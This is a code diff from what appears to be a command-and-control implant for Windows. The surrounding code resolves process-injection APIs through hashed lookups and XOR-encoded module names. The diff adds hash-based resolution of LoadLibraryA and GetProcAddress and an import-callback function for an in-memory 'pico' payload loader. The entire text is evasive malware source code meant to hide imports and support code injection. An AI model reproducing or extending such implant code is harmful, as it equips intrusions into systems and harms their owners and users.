@@ -2,6 +2,7 @@
 
 #include "api_hash.h"
 #include "ndll.h"
+#include "pico_container.h"
 #include "wl_hashes.h"
 
 #include <stddef.h>
@@ -55,6 +56,8 @@ int wl_winapi_init(void) {
   RESOLVE(kernel32, write_process_memory, WRITEPROCESSMEMORY);
   RESOLVE(kernel32, queue_user_apc, QUEUEUSERAPC);
   RESOLVE(kernel32, create_remote_thread, CREATEREMOTETHREAD);
+  RESOLVE(kernel32, load_library_a, LOADLIBRARYA);
+  RESOLVE(kernel32, get_proc_address, GETPROCADDRESS);
 
   advapi32 = c2_win_module_load_xor(C2_HASH_MOD_ADVAPI32, advapi32_encoded,
                                     sizeof(advapi32_encoded), 0x5a);
@@ -78,3 +81,48 @@ int wl_winapi_init(void) {
 }
 
 #undef RESOLVE
+
+static uintptr_t wl_pico_load_library(const char *name, void *ctx) {
+  (void)ctx;
+  return (uintptr_t)g_wl.load_library_a(name);
+}
+
+static uintptr_t wl_pico_get_proc(uintptr_t module, const char *name,
+                                  void *ctx) {
+  (void)ctx;
+  return (uintptr_t)g_wl.get_proc_address((HMODULE)module, name);
+}
+
+int wl_pico_import_ops(pico_import_ops *ops) {
+  void *kernel32;
+
+  if (ops == NULL)
+    return -1;
+  ops->load_library = NULL;
+  ops->get_proc = NULL;
+  ops->load_library_address = 0;
+  ops->get_proc_address = 0;
+  ops->ctx = NULL;
+  if (g_wl.load_library_a == NULL || g_wl.get_proc_address == NULL) {
+    kernel32 = c2_win_module_find_hash(C2_HASH_MOD_KERNEL32);
+    if (kernel32 == NULL)
+      return -1;
+    if (g_wl.load_library_a == NULL) {
+      g_wl.load_library_a =
+          (__typeof__(g_wl.load_library_a))c2_win_module_symbol_hash(
+              kernel32, WL_HASH_LOADLIBRARYA, 0);
+    }
+    if (g_wl.get_proc_address == NULL) {
+      g_wl.get_proc_address =
+          (__typeof__(g_wl.get_proc_address))c2_win_module_symbol_hash(
+              kernel32, WL_HASH_GETPROCADDRESS, 0);
+    }
+  }
+  if (g_wl.load_library_a == NULL || g_wl.get_proc_address == NULL)
+    return -1;
+  ops->load_library = wl_pico_load_library;
+  ops->get_proc = wl_pico_get_proc;
+  ops->load_library_address = (uintptr_t)g_wl.load_library_a;
+  ops->get_proc_address = (uintptr_t)g_wl.get_proc_address;
+  return 0;
+}
